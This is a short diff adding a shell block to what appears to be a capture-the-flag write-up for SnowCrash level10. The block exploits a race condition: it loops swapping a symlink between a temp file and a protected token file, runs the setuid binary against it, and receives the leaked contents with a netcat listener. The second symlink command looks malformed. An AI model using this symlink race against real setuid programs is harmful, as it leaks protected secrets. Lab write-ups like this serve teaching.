@@ -1,5 +1,11 @@
 # Abstract
 
+```shell
+level10@SnowCrash:~$ while true; do ln -sf /tmp/file /tmp/link; ln -sf ~/token/link; done
+level10@SnowCrash:~$ while true; do ~/level10 /tmp/link 127.0.0.1; done
+level10@SnowCrash:~$ nc -lk 6969
+```
+
 ***
 
 # Steps
